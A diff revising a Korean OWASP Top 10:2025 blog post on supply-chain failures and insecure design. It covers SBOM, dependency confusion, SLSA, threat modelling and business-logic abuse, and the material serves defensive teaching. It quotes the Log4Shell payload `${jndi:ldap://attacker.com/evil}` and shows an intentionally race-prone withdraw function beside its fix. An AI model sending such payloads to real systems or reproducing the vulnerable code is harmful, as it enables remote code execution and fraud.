@@ -1,7 +1,7 @@
 ---
 title: "코드 밖의 리스크 - OWASP Top 10:2025 ep.04"
 description: "내가 짠 코드가 아무리 안전해도, 끌어다 쓰는 의존성과 빌드 파이프라인이 뚫리면 의미가 없습니다. 그리고 설계 자체가 잘못되어 있다면 어떤 구현도 그것을 구해낼 수 없습니다."
-summary: "Software Supply Chain Failures(A03)와 Insecure Design(A06)을 다룹니다. 의존성 관리와 SBOM, dependency confusion, install script 위험, SLSA. 그리고 위협 모델링과 비즈니스 로직 악용까지. 스캐너에 잡히지 않고 설계 단계에서 봐야 하는 두 카테고리입니다."
+summary: "Software Supply Chain Failures(A03)와 Insecure Design(A06)을 다룹니다. 의존성 관리와 SBOM, dependency confusion, install script 위험, SLSA, 그리고 위협 모델링과 비즈니스 로직 악용까지 살펴봅니다. 스캐너에 잡히지 않고 설계 단계에서 봐야 하는 두 카테고리입니다."
 date: 2026-04-28
 tags: ["series", "develop", "backend", "devops", "security", "owasp", "supplychain", "sbom", "slsa", "threatmodeling", "securedesign"]
 thumbnail: ./cover.svg
@@ -10,7 +10,7 @@ draft: false
 
 ![](./cover.svg)
 
-지금까지의 모든 방어는 "내가 짠 코드"에 대한 것이었습니다. 그런데 현대 애플리케이션의 90% 이상은 남이 짠 코드의 조합입니다. 그리고 코드를 아무리 잘 짜도, 설계 자체가 잘못되어 있으면 그것을 구해낼 수 없습니다.
+지금까지의 모든 방어는 "내가 짠 코드"를 지키는 일이었습니다. 그런데 상용 애플리케이션 코드의 평균 70%는 남이 짠 오픈소스에서 왔습니다(Black Duck 2025 OSSRA). 그리고 코드를 아무리 잘 짜도, 설계 자체가 잘못되어 있으면 구현으로 메울 수 없습니다.
 
 ---
 
@@ -18,11 +18,11 @@ draft: false
 
 이번 편의 두 카테고리는 **"코드 라인 단위에서는 발견되지 않는 문제"** 라는 공통점이 있습니다.
 
-**Software Supply Chain Failures(A03)**는 2025년판에서 새로 강조된 카테고리입니다. 2021년의 "Vulnerable and Outdated Components"가 더 넓어져, 의존성뿐 아니라 빌드 파이프라인·아티팩트 무결성·배포 채널 전체를 포괄합니다. SolarWinds, Log4Shell, XZ Utils 백도어 같은 사건들이 이 카테고리의 무게를 끌어올렸습니다.
+**Software Supply Chain Failures(A03)** 는 2025년판에서 새로 강조된 카테고리입니다. 2021년의 "Vulnerable and Outdated Components"가 더 넓어져, 의존성뿐 아니라 빌드 파이프라인·아티팩트 무결성·배포 채널 전체를 포괄합니다. SolarWinds, Log4Shell, XZ Utils 백도어 같은 사건들이 이 카테고리의 무게를 끌어올렸습니다.
 
-**Insecure Design(A06)**은 2021년에 새로 추가되어 2025년에도 그대로 유지된 카테고리입니다. **"보안 통제가 없거나 효과가 없는 설계 결함"**을 다룹니다. 구현 결함이 아니라 설계 결함입니다. 코드는 의도대로 동작하지만 그 의도 자체가 잘못된 경우입니다.
+**Insecure Design(A06)** 은 2021년에 새로 추가되어 2025년에도 그대로 유지된 카테고리입니다. **"보안 통제가 없거나 효과가 없는 설계 결함"** 을 다룹니다. 구현 결함이 아니라 설계 결함입니다. 코드는 의도대로 동작하지만 그 의도 자체가 잘못된 경우입니다.
 
-두 카테고리가 만나는 지점은 **"빌드 직전이 아니라 설계 시점에 봐야 한다"**는 것입니다. 정적 스캐너로는 잡히지 않습니다. 사람이 의식적으로 던져야 할 질문들입니다.
+두 카테고리는 모두 **빌드 직전이 아니라 설계 시점에 봐야 합니다.** 정적 스캐너로는 잡히지 않아서 사람이 의식적으로 질문을 던져야 합니다.
 
 ---
 
@@ -30,51 +30,51 @@ draft: false
 
 ### 공급망 실패의 정체
 
-이 카테고리의 핵심 질문은 **"내가 실행하는 코드 중 내가 직접 작성한 것은 몇 퍼센트인가?"** 입니다. 답은 보통 1~5%입니다. 나머지는 의존성, 베이스 이미지, 빌드 도구, CI 액션, CDN 스크립트의 조합입니다. 이 중 하나라도 변조되면 우리 시스템에 침투할 통로가 됩니다.
+이 카테고리의 핵심 질문은 **"내가 실행하는 코드 중 내가 직접 작성한 것은 몇 퍼센트인가?"** 입니다. 답은 생각보다 작습니다. Black Duck 조사로는 애플리케이션 코드의 평균 70%가 오픈소스이고, 베이스 이미지·빌드 도구·CI 액션까지 넣으면 직접 작성한 비율은 더 줄어듭니다. 나머지는 의존성, 베이스 이미지, 빌드 도구, CI 액션, CDN 스크립트의 조합입니다. 이 중 하나라도 변조되면 우리 시스템에 침투할 통로가 됩니다.
 
 ![공급망 공격 경로를 3단계 칼럼으로 정리. STAGE 1·SOURCE(의존성 패키지·npm/PyPI/Maven): 악성 패키지 등록(typosquatting), 유지보수자 침해(계정 탈취), Dependency Confusion(내부 이름을 public 등록), 간접 의존성 침해(transitive 깊은 곳), 알려진 CVE 미패치. STAGE 2·BUILD(CI/CD 파이프라인·GitHub Actions/Jenkins): 빌드 시스템 침투(SolarWinds 패턴), CI 시크릿 탈취, 악성 GitHub Action(태그 미고정), Install script 실행(npm postinstall), 베이스 이미지 변조. STAGE 3·DISTRIBUTE(CDN/자동 업데이트/사용자 환경): CDN 변조(Polyfill.io 패턴), 서명 없는 자동 업데이트, 레지스트리 침해. 마지막은 최종 표적인 "우리 서비스"로 화살표가 모임](sec-04-01-supply-chain-vectors.svg)
 
 공격은 세 단계 중 어느 곳에서나 시작될 수 있습니다.
 
-**Stage 1 - Source**: 우리가 가져오는 패키지 자체가 악성. typosquatting(`requets`처럼 오타 이름), 유지보수자 침해, dependency confusion, 간접 의존성을 통한 침투, 알려진 CVE 미패치.
+**Stage 1 - Source**: 가져오는 패키지 자체가 악성인 경우입니다. typosquatting(`requets`처럼 오타 이름), 유지보수자 침해, dependency confusion, 간접 의존성을 통한 침투, 알려진 CVE 미패치 등이 있습니다.
 
-**Stage 2 - Build**: 빌드 시스템이 침투됨. CI/CD에 백도어가 주입되어 정상 코드를 빌드해도 결과물에 악성 코드가 포함됨. SolarWinds 패턴.
+**Stage 2 - Build**: 빌드 시스템이 침투된 경우입니다. CI/CD에 백도어가 주입되어 정상 코드를 빌드해도 결과물에 악성 코드가 포함됩니다. SolarWinds가 이 패턴입니다.
 
-**Stage 3 - Distribute**: 배포 채널 침해. CDN 변조(polyfill.io), 자동 업데이트 우회, 패키지 레지스트리 계정 탈취.
+**Stage 3 - Distribute**: 배포 채널이 침해된 경우입니다. CDN 변조(polyfill.io), 자동 업데이트 우회, 패키지 레지스트리 계정 탈취 등이 있습니다.
 
 ### 실제 사례
 
-**Log4Shell (CVE-2021-44228, 2021년 12월)**. Java 로깅 라이브러리 Log4j의 한 줄짜리 취약점입니다. 로그에 `${jndi:ldap://attacker.com/evil}` 같은 문자열이 들어가면 원격 코드가 실행됩니다. 발표 직후 모든 조직이 같은 질문을 했습니다. **"우리가 Log4j 쓰나? 어디에서?"** SBOM이 있는 조직은 30분 안에 답했고, 없는 조직은 며칠 걸렸습니다.
+**Log4Shell (CVE-2021-44228, 2021년 12월)**: Java 로깅 라이브러리 Log4j의 한 줄짜리 취약점입니다. 로그에 `${jndi:ldap://attacker.com/evil}` 같은 문자열이 들어가면 원격 코드가 실행됩니다. 발표 직후 모든 조직이 같은 질문을 했습니다. **"우리가 Log4j 쓰나? 어디에서?"** SBOM이 있는 조직은 30분 안에 답했고, 없는 조직은 며칠 걸렸습니다.
 
-**XZ Utils 백도어 (CVE-2024-3094, 2024년 3월)**. 리눅스 압축 라이브러리 xz/liblzma의 5.6.0 / 5.6.1 버전에 백도어가 삽입됐습니다. 발견된 것이 거의 기적이었습니다. **공격자가 2년에 걸쳐 점진적으로 유지보수자 신뢰를 쌓고** 권한을 받은 뒤 백도어를 심었습니다. SSH 데몬을 우회할 수 있는 백도어가 주요 리눅스 배포판에 들어가기 직전에 발견됐습니다. "공급망 공격이 얼마나 길게 준비될 수 있는가"를 보여준 사례입니다.
+**XZ Utils 백도어 (CVE-2024-3094, 2024년 3월)**: 리눅스 압축 라이브러리 xz/liblzma의 5.6.0 / 5.6.1 버전에 백도어가 삽입됐습니다. 발견된 것이 거의 기적이었습니다. **공격자가 2년에 걸쳐 점진적으로 유지보수자 신뢰를 쌓고** 권한을 받은 뒤 백도어를 심었습니다. SSH 데몬을 우회할 수 있는 백도어가 주요 리눅스 배포판에 들어가기 직전에 발견됐습니다. "공급망 공격이 얼마나 길게 준비될 수 있는가"를 보여준 사례입니다.
 
-**event-stream npm (2018)**. 인기 npm 패키지의 유지보수자가 권한을 신원 불명의 사람에게 양도했습니다. 다음 릴리스에 암호화폐 지갑 탈취 코드가 삽입됐습니다. 수많은 프로젝트가 영향받았습니다.
+**event-stream npm (2018)**: 인기 npm 패키지의 유지보수자가 권한을 신원 불명의 사람에게 양도했습니다. 다음 릴리스에 암호화폐 지갑 탈취 코드가 삽입됐습니다. 수많은 프로젝트가 영향받았습니다.
 
-**SolarWinds Orion (2020)**. 빌드 시스템 자체가 침투당했습니다. 정상 서명된 업데이트로 18,000개 조직에 백도어가 배포됐습니다. "공식 채널의 신뢰"가 무너진 사건입니다.
+**SolarWinds Orion (2020)**: 빌드 시스템 자체가 침투당했습니다. 정상 서명된 업데이트로 18,000개 조직에 백도어가 배포됐습니다. "공식 채널의 신뢰"가 무너진 사건입니다.
 
-**Capital One (2019)**. SSRF 한 번이 IAM 자격증명 탈취로 이어져 1억 명 데이터가 유출됐습니다. 정확히는 클라우드 설정 결함이지만, 공급망 차원으로 보면 "사용 중인 클라우드 서비스의 메타데이터 엔드포인트를 어떻게 다룰지"가 빠져 있던 설계 문제입니다.
+**Capital One (2019)**: SSRF 한 번이 IAM 자격증명 탈취로 이어져 1억 명 데이터가 유출됐습니다. 정확히는 클라우드 설정 결함이지만, 공급망 차원으로 보면 "사용 중인 클라우드 서비스의 메타데이터 엔드포인트를 어떻게 다룰지"가 빠져 있던 설계 문제입니다.
 
 ### 의존성 관리의 기본기
 
-#### Lockfile은 협상이 아닙니다
+#### Lockfile은 반드시 commit
 
 `package-lock.json`, `yarn.lock`, `pnpm-lock.yaml`, `Pipfile.lock`, `poetry.lock`, `Gemfile.lock`은 **반드시 commit하세요.** 그리고 CI에서는 `npm ci`(lockfile 정확히 따르기)를 쓰지 `npm install`을 쓰지 않습니다.
 
-이유: lockfile이 없으면 같은 코드를 빌드해도 매번 다른 의존성 트리가 나올 수 있습니다. 어느 빌드는 안전한 버전, 어느 빌드는 취약한 버전. 재현성과 보안 양쪽 모두 무너집니다.
+이유: lockfile이 없으면 같은 코드를 빌드해도 매번 다른 의존성 트리가 나올 수 있습니다. 어느 빌드는 안전한 버전이고 어느 빌드는 취약한 버전이 됩니다. 재현성과 보안 양쪽 모두 무너집니다.
 
 ```bash
 # CI에서는 항상 lockfile 기준
 npm ci      # package-lock.json 정확히
 yarn install --frozen-lockfile
 pip install -r requirements.txt --no-deps
-poetry install --no-update
+poetry install
 ```
 
 #### SBOM 생성과 활용
 
 **SBOM(Software Bill of Materials)** 은 우리 애플리케이션이 사용하는 모든 컴포넌트의 명세입니다. Log4Shell 같은 사건이 터졌을 때 "우리가 영향받는가"를 30분 안에 답할 수 있게 하는 도구입니다.
 
-![SBOM 운영 흐름을 3단계로 정리. STEP 1·GENERATE(생성): 빌드 시 자동 생성된 SBOM이 산출되며 도구로 Syft·CycloneDX 등을 사용. STEP 2·SCAN(스캔): Trivy로 SBOM·이미지·IaC를 통합 스캔(`trivy sbom sbom.json`)하고, Dependabot/Renovate가 PR을 자동 생성(`dependabot.yml`). STEP 3·RESPOND(대응): 긴급(CVSS 9+)은 24시간 내 패치 또는 우회 조치, 중요(CVSS 7~8.9)는 1주일 내, 일반은 정기 업데이트 사이클. 하단에 Log4Shell 사례 회고: SBOM이 있는 조직은 30분, 없는 조직은 며칠이 걸렸다는 메시지](sec-04-02-sbom-flow.svg)
+![SBOM 운영 흐름을 3단계로 정리. STEP 1·GENERATE(생성): 빌드 시 자동 생성된 SBOM이 산출되며 도구로 Syft·CycloneDX 등을 사용. STEP 2·SCAN(스캔): Trivy로 SBOM·이미지·IaC를 통합 스캔(`trivy sbom sbom.json`)하고, Dependabot/Renovate가 PR을 자동 생성(`dependabot.yml`). STEP 3·RESPOND(대응): 긴급(CVSS 9+)은 24시간 내 패치 또는 우회 조치, 중요(CVSS 7\~8.9)는 1주일 내, 일반은 정기 업데이트 사이클. 하단에 Log4Shell 사례 회고: SBOM이 있는 조직은 30분, 없는 조직은 며칠이 걸렸다는 메시지](sec-04-02-sbom-flow.svg)
 
 ```bash
 # Syft — 컨테이너 이미지·디렉토리에서 SBOM 생성
@@ -137,17 +137,17 @@ updates:
 모든 CVE를 즉시 패치할 수 없습니다. 합리적인 기준이 필요합니다.
 
 - **CVSS 9+ (Critical) + 실제 활용 중**: 24시간 내 패치 또는 우회 조치
-- **CVSS 7~8.9 (High)**: 1주일 내
-- **CVSS 4~6.9 (Medium)**: 정기 사이클
+- **CVSS 7\~8.9 (High)**: 1주일 내
+- **CVSS 4\~6.9 (Medium)**: 정기 사이클
 - **사용하지 않는 코드 경로**: 후순위지만 추적은 유지
 
-**EPSS (Exploit Prediction Scoring System)** 점수도 함께 봅니다. CVSS는 "잠재적 심각도", EPSS는 "실제 악용될 확률". 둘이 다른 지표입니다. CVSS는 높지만 EPSS가 낮은 취약점은 후순위로 미룰 수 있고, 그 반대도 마찬가지입니다.
+**EPSS (Exploit Prediction Scoring System)** 점수도 함께 봅니다. CVSS는 "잠재적 심각도"를, EPSS는 "실제 악용될 확률"을 나타내는 서로 다른 지표입니다. CVSS는 높지만 EPSS가 낮은 취약점은 후순위로 미룰 수 있고, 그 반대도 마찬가지입니다.
 
 ### Dependency Confusion 공격
 
-조심해야 할 특수 패턴 하나를 따로 짚습니다. 2021년 Alex Birsan이 시연하면서 유명해진 공격입니다.
+2021년 Alex Birsan이 시연하면서 유명해진 공격입니다.
 
-**시나리오**: 우리 회사가 내부에서 `mycompany-utils`라는 private 패키지를 npm 사내 레지스트리에 두고 사용합니다. 공격자가 같은 이름 `mycompany-utils`를 **public npmjs.com에 더 높은 버전으로 등록**합니다. 빌드 도구가 잘못 설정되어 있으면 public 버전을 우선 가져옵니다. 결과: 공격자 코드가 우리 빌드에 들어옵니다.
+**시나리오**: 우리 회사가 내부에서 `mycompany-utils`라는 private 패키지를 npm 사내 레지스트리에 두고 사용합니다. 공격자가 같은 이름 `mycompany-utils`를 **public npmjs.com에 더 높은 버전으로 등록**합니다. 빌드 도구가 잘못 설정되어 있으면 public 버전을 우선 가져옵니다. 그러면 공격자 코드가 빌드에 들어옵니다.
 
 **방어**:
 
@@ -180,7 +180,7 @@ npm rebuild some-trusted-package
 `FROM ubuntu:latest`는 두 가지 문제가 있습니다.
 
 1. **`latest` 태그는 변동**합니다. 어제 빌드와 오늘 빌드가 다른 이미지일 수 있습니다.
-2. **풀 OS 이미지는 공격 표면이 큽니다**. 우리가 안 쓰는 바이너리도 다 깔려 있습니다.
+2. **풀 OS 이미지는 공격 표면이 큽니다**. 애플리케이션이 쓰지 않는 바이너리도 다 깔려 있습니다.
 
 ```dockerfile
 # 나쁨
@@ -188,14 +188,14 @@ FROM ubuntu:latest
 RUN apt-get update && apt-get install -y python3
 
 # 좋음 — distroless, digest 고정
-FROM gcr.io/distroless/python3-debian12@sha256:abc123...
+FROM gcr.io/distroless/python3-debian13@sha256:abc123...
 ```
 
 베이스 이미지 자체도 정기 업데이트가 필요합니다. Renovate가 이것도 처리해줍니다.
 
 ### CI/CD 파이프라인 보호
 
-ep.03에서 일부 다뤘던 내용을 더 깊게 봅니다. 빌드 파이프라인이 침투되면 코드 리뷰를 우회한 임의 코드 배포가 가능합니다.
+빌드 파이프라인이 침투되면 코드 리뷰를 우회한 임의 코드 배포가 가능합니다(참고: [ep.03 신뢰 경계의 관리](/web-security-owasp-2025-ep-03/)).
 
 ```yaml
 # 외부 액션을 commit SHA로 고정 (태그 변경 가능성 차단)
@@ -223,14 +223,14 @@ on:
 
 ### SLSA 프레임워크
 
-**SLSA (Supply-chain Levels for Software Artifacts)** 는 Google이 주도하는 공급망 보안 프레임워크입니다. Level 1~4로 단계적 도입이 가능합니다.
+**SLSA (Supply-chain Levels for Software Artifacts)** 는 OpenSSF가 관리하는 공급망 보안 프레임워크(처음 Google이 제안)입니다. v1.0 기준 Build L0\~L3로 단계적 도입이 가능합니다.
 
+- **L0**: 보장 없음
 - **L1**: 빌드 자동화 + provenance 기록
 - **L2**: 호스팅된 빌드 시스템 + 인증된 출처
 - **L3**: 격리된 빌드 환경
-- **L4**: 양방향 검증 + 재현 가능한 빌드
 
-처음부터 L4를 목표로 하지 말고 L1부터 단계적으로 도입하세요. **npm 9+의 `--provenance` 플래그**가 가장 쉬운 시작점입니다. `npm publish --provenance`로 발행한 패키지는 npmjs.com에 "Built and signed on a public CI/CD" 배지가 표시됩니다.
+L1부터 단계적으로 L3까지 도입하세요. **npm 9.5.0 이상의 `--provenance` 플래그**가 가장 쉬운 시작점입니다. `npm publish --provenance`로 발행한 패키지는 npmjs.com에 "Built and signed on a public CI/CD" 배지가 표시됩니다.
 
 ### 어떻게 확인하는가
 
@@ -252,7 +252,7 @@ diff <(jq '.components | sort_by(.name)' sbom-old.json) \
      <(jq '.components | sort_by(.name)' sbom-current.json)
 
 # 시크릿 누출 검사 (이전 commit 포함)
-gitleaks detect --source . --verbose
+gitleaks git --verbose .
 trufflehog filesystem ./
 
 # Dockerfile 정적 분석
@@ -282,11 +282,11 @@ license-checker --production --summary
 
 ### 더 파고들 포인트
 
-**Reproducible Builds**. 같은 소스로 빌드하면 항상 비트 단위로 동일한 바이너리가 나오는 빌드입니다. 빌드 결과물 검증의 끝판왕입니다. Debian, Arch Linux 등이 적용 중입니다. 일반 애플리케이션도 timestamp·경로 의존성 제거로 점진적으로 도달할 수 있습니다.
+**Reproducible Builds**: 같은 소스로 빌드하면 항상 비트 단위로 동일한 바이너리가 나오는 빌드입니다. 빌드 결과물 검증의 끝판왕입니다. Debian, Arch Linux 등이 적용 중입니다. 일반 애플리케이션도 timestamp·경로 의존성 제거로 점진적으로 도달할 수 있습니다.
 
-**Sigstore Cosign keyless signing**. OIDC 기반으로 키 없이 컨테이너 이미지에 서명합니다. 키 관리 부담 없이 공급망 검증을 시작할 수 있는 가장 쉬운 방법입니다.
+**Sigstore Cosign keyless signing**: OIDC 기반으로 키 없이 컨테이너 이미지에 서명합니다. 키 관리 부담 없이 공급망 검증을 시작할 수 있는 가장 쉬운 방법입니다.
 
-**Vulnerability Exploitability eXchange (VEX)**. "이 CVE가 우리 제품에 영향이 있는가"를 표준 포맷으로 명시합니다. 모든 CVE에 대응하는 대신 진짜 영향 있는 것만 추리는 도구입니다.
+**Vulnerability Exploitability eXchange (VEX)**: "이 CVE가 우리 제품에 영향이 있는가"를 표준 포맷으로 명시합니다. 모든 CVE에 대응하는 대신 진짜 영향 있는 것만 추리는 도구입니다.
 
 ---
 
@@ -296,7 +296,7 @@ license-checker --production --summary
 
 A06이 어렵습니다. 다른 카테고리는 "이런 패턴은 잘못됐다"를 명확히 짚을 수 있는데, A06은 **"보안 통제가 처음부터 빠진 설계"** 라는 추상적인 영역이기 때문입니다.
 
-OWASP의 정의를 가져오면: *"Insecure design is a broad category representing different weaknesses, expressed as 'missing or ineffective control design.'"* - 통제 자체가 없거나 효과가 없는 설계입니다.
+OWASP는 이 카테고리를 *"Insecure design is a broad category representing different weaknesses, expressed as 'missing or ineffective control design.'"* 라고 정의합니다. 통제 자체가 없거나 효과가 없는 설계라는 뜻입니다.
 
 구체적인 예시:
 - 비밀번호 재설정 질문이 SNS에서 답을 찾을 수 있는 것 (생일, 출신 학교 등)
@@ -304,7 +304,7 @@ OWASP의 정의를 가져오면: *"Insecure design is a broad category represent
 - 1인 1쿠폰 의도이지만 동시 요청을 막는 메커니즘이 설계에 없음
 - 자동완성으로 다른 사용자의 정보를 추측 가능
 
-이런 것들은 **코드 라인을 보면 정상**입니다. 의도대로 동작하기 때문입니다. 문제는 의도 자체가 잘못된 것입니다.
+이런 것들은 **코드 라인을 보면 정상**입니다. 의도대로 동작하기 때문입니다. 문제는 의도 자체가 잘못됐다는 점입니다.
 
 ### Threat Modeling - 설계 단계의 도구
 
@@ -349,7 +349,7 @@ Microsoft가 만든 STRIDE는 위협을 6가지 범주로 봅니다.
 > - **D**oS: 같은 이메일로 무한 재설정 요청? → Rate limit 필요. **발견된 위협**.
 > - **E**oP: 재설정 후 권한 변경 가능? → 재설정은 비밀번호만 바꾸고 권한 건드리지 않음.
 
-위 단계만 해도 두 가지 빠진 통제가 발견됩니다. 이게 위협 모델링의 가치입니다.
+위 단계만 거쳐도 빠진 통제 두 가지를 찾을 수 있습니다.
 
 ### Secure by Default
 
@@ -361,19 +361,19 @@ Microsoft가 만든 STRIDE는 위협을 6가지 범주로 봅니다.
 - 입력 검증: 기본 strict, 느슨함은 명시적 옵트인
 - 에러 메시지: 기본 generic, 상세는 내부 로그에만
 
-기본값이 안전하면 **실수해도 사고가 나지 않습니다**. 기본값이 위험하면 누군가 매번 의식적으로 보안을 켜야 하는데, 이건 결국 빠뜨립니다.
+기본값이 안전하면 **실수해도 사고가 나지 않습니다**. 기본값이 위험하면 누군가 매번 의식적으로 보안을 켜야 하는데, 결국 누군가는 빠뜨리게 됩니다.
 
 ### Defense in Depth
 
 여러 레이어로 방어합니다. 한 레이어가 뚫려도 다음 레이어가 막도록 합니다.
 
-ep.01의 IDOR 예시를 다시 보면: 애플리케이션 권한 체크 → DB 쿼리의 소유자 제약 → DB 컬럼 권한 → audit log. 4중 방어입니다. 어느 한 곳이 뚫려도 나머지가 받쳐줍니다.
+[ep.01 인증과 인가의 경계](/web-security-owasp-2025-ep-01/)에서 다룬 IDOR 예시를 다시 보면 애플리케이션 권한 체크 → DB 쿼리의 소유자 제약 → DB 컬럼 권한 → audit log로 이어지는 4중 방어입니다. 어느 한 곳이 뚫려도 나머지가 받쳐줍니다.
 
-설계 단계에서 자주 빠지는 함정: **"여기서 검증하니까 저기서는 안 해도 된다"**. 시간이 지나면 "여기"의 검증이 어떤 이유로 빠지거나 우회되고, "저기"는 처음부터 검증을 안 했기 때문에 사고가 납니다.
+설계 단계에서는 **"여기서 검증하니까 저기서는 안 해도 된다"** 는 함정에 자주 빠집니다. 시간이 지나면 "여기"의 검증이 어떤 이유로 빠지거나 우회되고, "저기"는 처음부터 검증을 안 했기 때문에 사고가 납니다.
 
 ### 비즈니스 로직 악용
 
-설계 결함이 가장 많이 나타나는 영역. **자동 스캐너로는 절대 잡히지 않는** 영역이기도 합니다.
+설계 결함이 가장 많이 나타나는 영역입니다. **자동 스캐너로는 절대 잡히지 않는** 영역이기도 합니다.
 
 ![비즈니스 로직 악용 4패턴 2×2 그리드. 1) RACE CONDITION(동시 요청 경쟁 조건): 같은 쿠폰을 동시에 50번 사용 요청하면 잔액 체크와 차감 사이의 틈에서 한도를 초과, 방어는 DB 트랜잭션+락(SELECT FOR UPDATE)·멱등키. 2) NEGATIVE/OVERFLOW(음수·오버플로우 입력): 환불 금액에 -100을 넣으면 +100이 더해지거나 수량에 큰 수로 정수 오버플로우, 방어는 입력 범위 검증(min/max)·서명 정수 경계 체크. 3) STEP SKIPPING(단계 우회): 결제 페이지를 건너뛰고 "결제 완료" 콜백 URL을 직접 호출해 무료 구매, 방어는 서버 측 상태 머신·각 단계 전제 조건 검증·서명된 토큰. 4) REPLAY/STACKING(재사용·중첩 적용): 중첩 불가 쿠폰 두 개를 UI 검증만 있을 때 동시 적용하거나 일회성 토큰 재사용, 방어는 서버 측 정책 검증·사용된 토큰 DB 기록과 재사용 차단](sec-04-05-business-logic-exploit.svg)
 
@@ -392,7 +392,8 @@ def withdraw(user_id, amount):
 
 # 동시에 50원 출금 요청 50개를 보내면?
 # 모두 1번 단계에서 100원을 보고, 모두 2번 통과, 모두 3번 차감
-# 잔액이 -2400원이 됨
+# 잔액은 50원으로 남지만 출금은 50번(2,500원) 발생
+# 마지막 쓰기가 앞선 차감을 덮어써 잔액 기록과 실제 출금이 불일치
 
 # 안전: DB 레벨 락 또는 원자적 연산
 def withdraw(user_id, amount):
@@ -432,7 +433,7 @@ def refund(amount):
                                               ↑ 결제 없이 직접 호출하면?
 ```
 
-방어: 서버 측 상태 머신. 각 단계는 이전 단계 완료를 검증합니다. 또는 단계 사이에 서명된 토큰을 전달합니다.
+서버 측 상태 머신으로 방어합니다. 각 단계는 이전 단계 완료를 검증합니다. 또는 단계 사이에 서명된 토큰을 전달합니다.
 
 #### 패턴 4: 재사용·중첩
 
@@ -455,10 +456,10 @@ def use_coupon(coupon_code, user_id):
 
 #### 패턴 5: 자동완성·열거를 통한 정보 수집
 
-회원가입 폼의 "이미 사용 중인 이메일입니다" 메시지 → 가입자 이메일 enumeration.
-비밀번호 재설정의 "해당 이메일이 등록되지 않았습니다" → 같은 문제입니다.
+- 회원가입 폼의 "이미 사용 중인 이메일입니다" 메시지 → 가입자 이메일 enumeration이 가능합니다.
+- 비밀번호 재설정의 "해당 이메일이 등록되지 않았습니다" → 같은 문제입니다.
 
-방어: 두 경우 모두 동일한 generic 메시지 ("재설정 메일을 보냈습니다, 등록된 계정이라면").
+두 경우 모두 동일한 generic 메시지 ("재설정 메일을 보냈습니다, 등록된 계정이라면")로 방어합니다.
 
 ### Rate Limiting의 설계
 
@@ -485,7 +486,7 @@ location /api/ {
 }
 ```
 
-레이어별 다중 적용도 고려: WAF / CDN 단 + nginx / load balancer 단 + 애플리케이션 단. 한 레이어가 우회돼도 다음이 받아칩니다.
+레이어별 다중 적용(WAF / CDN 단 + nginx / load balancer 단 + 애플리케이션 단)도 고려합니다. 한 레이어가 우회돼도 다음이 받아칩니다.
 
 ### A06 체크리스트
 
@@ -505,13 +506,13 @@ location /api/ {
 
 ### 더 파고들 포인트
 
-**Abuse Cases**. 일반적인 user story("사용자는 X를 할 수 있다") 외에 **abuser story**("악의적 사용자는 Y를 시도할 수 있다")를 함께 작성합니다. 각 abuser story에 대한 방어를 acceptance criteria에 포함합니다.
+**Abuse Cases**: 일반적인 user story("사용자는 X를 할 수 있다") 외에 **abuser story**("악의적 사용자는 Y를 시도할 수 있다")를 함께 작성합니다. 각 abuser story에 대한 방어를 acceptance criteria에 포함합니다.
 
-**Misuse Case Analysis**. 정상 사용 흐름(use case)과 악용 흐름(misuse case)을 같은 다이어그램에 그려 대비시키는 기법입니다. 빠진 통제가 시각적으로 드러납니다.
+**Misuse Case Analysis**: 정상 사용 흐름(use case)과 악용 흐름(misuse case)을 같은 다이어그램에 그려 대비시키는 기법입니다. 빠진 통제가 시각적으로 드러납니다.
 
-**Pre-mortem**. 프로젝트가 보안 사고로 망한 미래를 가정하고 "왜 망했을까"를 역추적하는 워크숍입니다. 위협 모델링의 변형입니다.
+**Pre-mortem**: 프로젝트가 보안 사고로 망한 미래를 가정하고 "왜 망했을까"를 역추적하는 워크숍입니다. 위협 모델링의 변형입니다.
 
-**Trust on First Use (TOFU) 위험**. SSH key, certificate pinning, Passkey 등에서 "처음 본 것을 신뢰" 패턴의 한계입니다. 첫 접속이 중간자에 노출되면 그 신뢰가 영구적 약점이 됩니다.
+**Trust on First Use (TOFU) 위험**: SSH key, certificate pinning, Passkey 등에서 "처음 본 것을 신뢰" 패턴의 한계입니다. 첫 접속이 중간자에 노출되면 그 신뢰가 영구적 약점이 됩니다.
 
 ---
 
@@ -521,7 +522,7 @@ A03과 A06은 다른 카테고리들과 자주 연쇄됩니다.
 
 **패턴 1: 의존성 CVE → 알려진 공격 → 데이터 유출**
 
-알려진 CVE가 있는 라이브러리를 패치하지 않은 상태입니다. 공격자는 공개된 PoC 코드로 진입합니다. 인증 우회 또는 RCE → 데이터 탈취로 이어집니다. **CVE 공개 → 공격 시작**까지 평균 며칠 이내입니다. MTTP를 짧게 가져가는 것이 핵심입니다.
+알려진 CVE가 있는 라이브러리를 패치하지 않은 상태입니다. 공격자는 공개된 PoC 코드로 진입합니다. 인증 우회 또는 RCE → 데이터 탈취로 이어집니다. **CVE 공개 → 공격 시작**까지 평균 며칠 이내입니다(Google Cloud·Mandiant 분석, 2023년 평균 5일). 그래서 MTTP를 짧게 가져가야 합니다.
 
 **패턴 2: Dependency confusion → 빌드 침투 → 정식 배포**
 
@@ -529,11 +530,11 @@ A03과 A06은 다른 카테고리들과 자주 연쇄됩니다.
 
 **패턴 3: 설계 결함 + 정상 코드 = 사고**
 
-쿠폰 시스템에 race condition. 코드 리뷰 통과. 자동 테스트 통과. 정적 스캐너 통과. 그러나 동시 요청 50개로 1인 50개 사용이 가능합니다. **위협 모델링이 있었다면 설계 단계에서 발견**됐을 문제입니다.
+쿠폰 시스템에 race condition이 있어도 코드 리뷰, 자동 테스트, 정적 스캐너를 모두 통과합니다. 그러나 동시 요청 50개로 1인 50개 사용이 가능합니다. **위협 모델링이 있었다면 설계 단계에서 발견**됐을 문제입니다.
 
 **패턴 4: Rate limit 부재 → credential stuffing → 계정 탈취**
 
-`/login` 엔드포인트에 rate limit이 없습니다. 공격자가 유출된 자격증명 목록으로 봇 공격을 합니다. 일부 계정 탈취에 성공합니다. 이어서 ep.01의 인증 카테고리 사고로 발전합니다.
+`/login` 엔드포인트에 rate limit이 없습니다. 공격자가 유출된 자격증명 목록으로 봇 공격을 합니다. 일부 계정 탈취에 성공합니다. 이어서 [ep.01 인증과 인가의 경계](/web-security-owasp-2025-ep-01/)에서 다룬 인증 카테고리 사고로 발전합니다.
 
 ---
 
@@ -575,9 +576,9 @@ A03과 A06은 다른 카테고리들과 자주 연쇄됩니다.
 - OWASP. *Software Component Verification Standard (SCVS)*. https://owasp.org/www-project-software-component-verification-standard/
 - SLSA. *Supply-chain Levels for Software Artifacts*. https://slsa.dev
 - CISA. (2024). *Software Bill of Materials (SBOM)*. https://www.cisa.gov/sbom
